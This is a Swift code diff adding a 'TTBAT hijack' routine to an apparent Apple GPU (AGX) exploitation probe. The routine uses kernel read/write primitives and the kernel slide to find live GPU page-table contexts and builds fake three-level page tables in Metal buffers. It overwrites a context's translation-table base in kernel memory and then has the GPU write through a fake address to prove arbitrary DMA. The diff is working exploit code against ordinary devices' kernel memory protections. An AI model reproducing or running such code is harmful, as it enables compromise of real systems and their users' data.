@@ -181,6 +181,9 @@ final class AGXUATProbe {
         if !touch(b, value: K.markerB, queue: queue, pso: pso) {
             emit("WARN: touch B did not complete")
         }
+        if !touch(c, value: K.markerC, queue: queue, pso: pso) {
+            emit("WARN: touch C did not complete")
+        }
         emit(String(format: "CPU read-back A[0]=0x%08x B[0]=0x%08x",
                     a.contents().load(as: UInt32.self),
                     b.contents().load(as: UInt32.self)))
@@ -200,11 +203,12 @@ final class AGXUATProbe {
             agxObjectGraph(vaA: vaA, vaB: vaB)
             agxUATWalk(vaA: vaA, vaB: vaB, vaC: vaC)
             if let wrPSO {
-                agxUATRetarget(a: a, b: b, vaA: vaA, vaB: vaB,
-                               mA: K.markerA, mB: K.markerB,
-                               queue: queue, wrPSO: wrPSO)
+                agxUATHijack(a: a, b: b, c: c,
+                             vaA: vaA, vaB: vaB, vaC: vaC,
+                             mA: K.markerA, queue: queue,
+                             pso: pso, wrPSO: wrPSO)
             } else {
-                emit("RT: wr64 pipeline unavailable; no retarget test")
+                emit("TTB: wr64 pipeline unavailable; no hijack test")
             }
             emit("DIAG: done")
             return
@@ -669,6 +673,148 @@ final class AGXUATProbe {
             return
         }
         emit("RT: no live context found")
+    }
+
+    /// TTBAT hijack test.
+    ///
+    /// `gpu-region-base` (the per-context TTBR table) is mapped by the kernel
+    /// with `IOMemoryDescriptor` direction InOut, so it should be writable
+    /// through the kernel VA even though the leaf UAT tables are read-only.
+    ///
+    /// Build a fake 3-level hierarchy in three Metal buffers whose physical
+    /// pages are known from the walk, point the live context's TTBR0 at the
+    /// first, and have the GPU write through a VA that only exists in the fake
+    /// tables. A/B's old mappings are replicated so driver references stay
+    /// valid. TTBAT is restored afterwards.
+    private func agxUATHijack(a: MTLBuffer, b: MTLBuffer, c: MTLBuffer,
+                              vaA: UInt64, vaB: UInt64, vaC: UInt64,
+                              mA: UInt32, queue: MTLCommandQueue,
+                              pso: MTLComputePipelineState,
+                              wrPSO: MTLComputePipelineState) {
+        let slide = laramgr.shared.kernslide != 0 ? laramgr.shared.kernslide : ds_get_kernel_slide()
+        emit("TTB: start")
+        let rt = kread64(K.uatPhysRangeGlobal &+ slide)
+        guard isKernelPtr(rt) else { emit("TTB: no range table"); return }
+        var ranges: [PhysRange] = []
+        var off = 0
+        while off < 0x100 && ranges.count < 16 {
+            let start = kread64(rt &+ UInt64(off))
+            let virt = kread64(rt &+ UInt64(off + 8))
+            let pages = UInt64(kread32(rt &+ UInt64(off + 0x10)))
+            if start == 0 && virt == 0 && pages == 0 { break }
+            if pages != 0 && pages < 0x100000 && start != 0 && isKernelPtr(virt) {
+                ranges.append(PhysRange(start: start, virt: virt, pages: pages))
+            }
+            off += 0x18
+        }
+        let tb = kread64(K.uatRegionGlobals &+ slide &+ 0x10)
+        guard isKernelPtr(tb) else { emit("TTB: no TTBAT"); return }
+
+        let want = (UInt64(mA) << 32) | UInt64(mA)
+        let pcA = (vaA >> 36) & 7
+        let pdA = (vaA >> 25) & 0x7ff
+        let ptA = (vaA >> 14) & 0x7ff
+        let ptB = (vaB >> 14) & 0x7ff
+        let ptC = (vaC >> 14) & 0x7ff
+        let pcFake: UInt64 = 2
+        let fakeVA: UInt64 = (pcFake << 36) | 0x2000
+
+        for ctx in 0..<64 {
+            let t0 = kread64(tb &+ UInt64(ctx * 16))
+            if t0 == 0 { continue }
+            let base0 = t0 & 0x0000_ffff_ffff_fffe
+            guard let l1 = pa2va(base0, ranges) else { continue }
+            let l1e = kread64(l1 &+ (pcA &* 8))
+            guard (l1e & 1) != 0 else { continue }
+            guard let l2 = pa2va(l1e & 0x0000_ffff_ffff_c000, ranges) else { continue }
+            let l2e = kread64(l2 &+ (pdA &* 8))
+            guard (l2e & 1) != 0 else { continue }
+            guard let l3 = pa2va(l2e & 0x0000_ffff_ffff_c000, ranges) else { continue }
+            let pteA = kread64(l3 &+ (ptA &* 8))
+            guard (pteA & 1) != 0 else { continue }
+            guard let paAv = pa2va(pteA & 0x0000_ffff_ffff_c000, ranges) else { continue }
+            if kread64(paAv) != want { continue }
+
+            let pteB = kread64(l3 &+ (ptB &* 8))
+            let pteC = kread64(l3 &+ (ptC &* 8))
+            guard (pteB & 1) != 0, (pteC & 1) != 0 else {
+                emit("TTB: live ctx \(ctx) but B/C PTE invalid")
+                return
+            }
+            let paA = pteA & 0x0000_ffff_ffff_c000
+            let paB = pteB & 0x0000_ffff_ffff_c000
+            let paC = pteC & 0x0000_ffff_ffff_c000
+            emit(String(format: "TTB: LIVE ctx=%d pteA=0x%llx pteB=0x%llx pteC=0x%llx",
+                        ctx, pteA, pteB, pteC))
+            emit(String(format: "TTB: paA=0x%llx paB=0x%llx paC=0x%llx fakeVA=0x%llx",
+                        paA, paB, paC, fakeVA))
+
+            let tbl = pteA & 0xffff_fc00_0000_3fff
+            let tabB = tbl | paB
+            let tabC = tbl | paC
+            memset(a.contents(), 0, 0x4000)
+            memset(b.contents(), 0, 0x4000)
+            memset(c.contents(), 0, 0x4000)
+            let aw = a.contents().bindMemory(to: UInt64.self, capacity: 2048)
+            let bw = b.contents().bindMemory(to: UInt64.self, capacity: 2048)
+            let cw = c.contents().bindMemory(to: UInt64.self, capacity: 2048)
+            aw[Int(pcA)] = tabB
+            aw[Int(pcFake)] = tabB
+            bw[0] = tabC
+            bw[Int(pdA)] = tabC
+            cw[0] = pteA
+            cw[Int(ptA)] = pteA
+            cw[Int(ptB)] = pteB
+            emit(String(format: "TTB: A[%llu]=0x%llx A[%llu]=0x%llx B[0]=0x%llx B[%llu]=0x%llx C[0]=0x%llx C[%llu]=0x%llx C[%llu]=0x%llx",
+                        pcA, tabB, pcFake, tabB, tabC, pdA, tabC, pteA, ptA, pteA, ptB, pteB))
+
+            let slot = tb &+ UInt64(ctx * 16)
+            let orig = kread64(slot)
+            let asid = (orig >> 48) & 0xffff
+            let newTTBR = (asid << 48) | (paA & 0x0000_ffff_ffff_ffff) | 1
+            emit(String(format: "TTB: TTBAT slot=0x%llx orig=0x%llx new=0x%llx", slot, orig, newTTBR))
+            ds_kwrite64(slot, newTTBR)
+            let rb = kread64(slot)
+            emit(String(format: "TTB: readback=0x%llx", rb))
+            guard rb == newTTBR else {
+                emit("TTB: TTBAT write did not stick")
+                ds_kwrite64(slot, orig)
+                return
+            }
+
+            _ = touch(a, value: 0x11111111, queue: queue, pso: pso)
+            if let cb = queue.makeCommandBuffer(), let enc = cb.makeComputeCommandEncoder() {
+                enc.setComputePipelineState(wrPSO)
+                enc.setBuffer(a, offset: 0, index: 0)
+                var delta = Int64(bitPattern: fakeVA &- vaA)
+                var val: UInt64 = 0xDEAD_BEEF_CAFE_BABE
+                withUnsafeBytes(of: &delta) { raw in
+                    enc.setBytes(raw.baseAddress!, length: 8, index: 1)
+                }
+                withUnsafeBytes(of: &val) { raw in
+                    enc.setBytes(raw.baseAddress!, length: 8, index: 2)
+                }
+                enc.dispatchThreadgroups(MTLSize(width: 1, height: 1, depth: 1),
+                                         threadsPerThreadgroup: MTLSize(width: 1, height: 1, depth: 1))
+                enc.endEncoding()
+                cb.commit()
+                cb.waitUntilCompleted()
+                emit("TTB: wr64 status=\(cb.status.rawValue) err=\(cb.error?.localizedDescription ?? "none")")
+            }
+
+            let hit = a.contents().load(fromByteOffset: 0x2000, as: UInt64.self)
+            emit(String(format: "TTB: A[0x2000]=0x%llx", hit))
+            if hit == 0xDEAD_BEEF_CAFE_BABE {
+                emit("TTB: *** GPU DMA PROOF via TTBAT hijack ***")
+            } else {
+                emit("TTB: no DMA marker (TTBR not reloaded or fake table rejected)")
+            }
+
+            ds_kwrite64(slot, orig)
+            emit("TTB: restored TTBAT")
+            return
+        }
+        emit("TTB: no live context found")
     }
 
     private func expectedTranslator(_ slide: UInt64) -> UInt64 {
